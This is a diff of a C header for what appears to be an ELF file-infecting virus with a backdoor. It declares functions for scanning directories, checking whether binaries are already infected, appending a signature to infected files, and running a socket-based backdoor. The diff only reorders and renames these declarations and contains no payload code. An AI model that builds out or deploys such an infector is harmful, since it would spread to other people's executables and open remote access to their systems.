@@ -1,13 +1,10 @@
 #ifndef D34TH_H
 #define D34TH_H
 
-/* Includes */
 #include <dirent.h> // struct dirent
 #include <elf.h> // ElfN_Ehdr, ElfN_Phdr
 #include <stddef.h> // size_t
-#include <stdint.h> // uintN_t
 
-/* Macros */
 #define SIGNATURE "No more running for me, dawg. The reaper's finally calling my name."
 #define SIGNATURE_SIZE (sizeof(SIGNATURE) - 1)
 
@@ -21,7 +18,6 @@
 # define LOG(...) ((void)0)
 #endif
 
-/* Structures */
 typedef struct s_file {
 	const char *path;
 	int fd;
@@ -43,21 +39,20 @@ typedef struct s_backdoor {
 	int sockfd;	
 } t_backdoor;
 
-/* Prototypes */
-void scan_directory(t_backdoor *ctx, const char *path);
-void process_entry(t_backdoor *ctx, const char *path, struct dirent *entry);
-void process_file(t_backdoor *ctx, const char *path);
-
 int backdoor_init(t_backdoor *ctx);
 void backdoor_run(t_backdoor *ctx, t_file *file);
 void backdoor_close(t_backdoor *ctx);
 
+void scan_directory(t_backdoor *ctx, const char *path);
+void process_entry(t_backdoor *ctx, const char *path, struct dirent *entry);
+void process_file(t_backdoor *ctx, const char *path);
+
 int file_open(t_file *file, const char *path);
-void file_close(t_file *file);
 int file_map(t_file *file);
 void file_unmap(t_file *file);
+void file_close(t_file *file);
 
-bool is_file_infected(t_file *file);
+bool is_infected(t_file *file);
 bool is_valid_elf(t_file *file);
 int process_elf(t_file *file);
 int sign_generic_append(t_file *file);
